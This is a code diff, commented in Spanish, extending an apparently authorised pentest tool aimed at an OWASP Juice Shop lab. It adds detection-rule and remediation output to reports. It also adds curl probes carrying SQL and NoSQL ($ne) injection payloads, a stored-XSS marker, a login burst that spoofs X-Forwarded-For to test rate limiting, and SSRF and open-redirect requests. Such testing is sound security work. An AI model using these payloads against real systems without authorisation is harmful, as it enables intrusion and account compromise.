@@ -368,12 +368,44 @@ class Reporte:
                            f"Confirma el hallazgo: {forma['confirmacion']}",
                            "", "**Cómo se corrige:**", ""]
                 lineas += [f"- {paso}" for paso in forma["como_se_corrige"]]
-                lineas.append("")
+                # Fase 8: paquete de defensa por hallazgo.
+                from .defensa import paquete_defensa
+                defensa = paquete_defensa({
+                    "titulo": hallazgo.titulo,
+                    "severidad": hallazgo.severidad,
+                    "cwe": hallazgo.cwe})
+                prioridad = defensa["prioridad"]
+                lineas += [
+                    "",
+                    f"**Prioridad de corrección:** "
+                    f"{prioridad['nivel']} — "
+                    f"{prioridad['plazo_sugerido']}",
+                    "",
+                    "**Regla de detección sugerida** (borrador propio "
+                    "estilo Sigma/WAF; adaptar y probar con tráfico "
+                    "legítimo antes de bloquear):",
+                    "",
+                    "```yaml",
+                    defensa["regla_deteccion"].rstrip(),
+                    "```",
+                    "",
+                    f"**Verificación:** {defensa['verificacion']}",
+                    "",
+                ]
         else:
             lineas.append(
                 "Sin hallazgos registrados. Esto no prueba ausencia de "
                 "vulnerabilidades: prueba lo que se comprobó en el alcance."
             )
+        # Fase 8: grafo de activos sincronizado desde el estado.
+        try:
+            from .grafo import sincronizar_grafo, vista_grafo
+            grafo = sincronizar_grafo(self.estado, encargo_id)
+            lineas += ["", "## Grafo de activos", "",
+                       "```", vista_grafo(grafo), "```"]
+        except Exception as exc:  # el informe no se cae por el grafo
+            lineas += ["", "## Grafo de activos", "",
+                       f"Sin grafo disponible: {exc}"]
         lineas += ["", "## Denegaciones de la puerta de seguridad", ""]
         if denegaciones:
             lineas += [f"- {d.creado} — {d.detalle}" for d in denegaciones]
@@ -479,6 +511,11 @@ class Inyeccion(EspecialistaOWASP):
             _curl(f"{base}/rest/user/login", "-X", "POST",
                   "-H", "Content-Type: application/json",
                   "-d", '{"email":"\' OR 1=1--","password":"x"}'),
+            # Fase 8: NoSQL más allá del login (búsqueda/API).
+            _curl(f"{base}/rest/products/search"
+                  "?q%5B%24ne%5D=optimus-inexistente"),
+            _curl(f"{base}/rest/products/reviews"
+                  "?id%5B%24ne%5D=-1"),
         ]
 
 
@@ -495,9 +532,18 @@ class XSS(EspecialistaOWASP):
     def acciones_base(self, host, puerto):
         base = _base_url(host, puerto)
         marcador = "%3Coptimus-xss-7f3a%3E"
+        # Fase 8: XSS almacenado de laboratorio con marcador inocuo
+        # (etiqueta propia sin script; \u003c evita metacaracteres en
+        # el argv y el servidor lo decodifica a «<»).
+        cuerpo = (r'{"comment":"\u003coptimus-xss-7f3a\u003e",'
+                  r'"rating":1}')
         return [
             _curl(f"{base}/search?q={marcador}"),
             _curl(f"{base}/rest/products/search?q={marcador}"),
+            _curl(f"{base}/api/Feedbacks", "-X", "POST",
+                  "-H", "Content-Type: application/json",
+                  "-d", cuerpo),
+            _curl(f"{base}/api/Feedbacks"),
             _curl(f"{base}/", "-I"),
         ]
 
@@ -512,9 +558,9 @@ class AutenticacionJWT(EspecialistaOWASP):
         "y endpoints de identidad sin sesión. Máximo unas pocas "
         "credenciales documentadas, sin fuerza bruta.")
 
-    def acciones_base(self, host, puerto):
+    def acciones_base(self, host, puerto, ritmo: int = 5):
         base = _base_url(host, puerto)
-        return [
+        acciones = [
             _curl(f"{base}/rest/user/login", "-X", "POST",
                   "-H", "Content-Type: application/json",
                   "-d", '{"email":"admin@juice-sh.op",'
@@ -529,6 +575,17 @@ class AutenticacionJWT(EspecialistaOWASP):
                   "-d", '{"email":{"$ne":null},'
                         '"password":{"$ne":null}}'),
         ]
+        # Fase 8: ráfaga acotada al ritmo del contrato (máx. 5) de
+        # login fallido de laboratorio variando X-Forwarded-For, para
+        # detectar ausencia de límite/bloqueo. No es fuerza bruta.
+        for i in range(max(1, min(ritmo, 5))):
+            acciones.append(_curl(
+                f"{base}/rest/user/login", "-X", "POST",
+                "-H", "Content-Type: application/json",
+                "-H", f"X-Forwarded-For: 10.77.0.{10 + i}",
+                "-d", '{"email":"optimus-lab@example.invalid",'
+                      f'"password":"incorrecta-{i + 1}"}}'))
+        return acciones
 
 
 class ControlAccesoIDOR(EspecialistaOWASP):
@@ -599,7 +656,15 @@ class SSRFSubida(EspecialistaOWASP):
             _curl(f"{base}/profile/image/url", "-X", "POST",
                   "-H", "Content-Type: application/json",
                   "-d", f'{{"imageUrl":"{base}/robots.txt"}}'),
+            # Fase 8: diferencial SSRF contra destino inexistente del
+            # mismo objetivo del contrato.
+            _curl(f"{base}/profile/image/url", "-X", "POST",
+                  "-H", "Content-Type: application/json",
+                  "-d", f'{{"imageUrl":"{base}'
+                        '/optimus-inexistente-7f3a.txt"}'),
+            _curl(f"{base}/redirect?to={base}/robots.txt"),
             _curl(f"{base}/redirect?to={base}/"),
+            _curl(f"{base}/login?returnUrl={base}/robots.txt"),
             _curl(f"{base}/file-upload"),
         ]
 
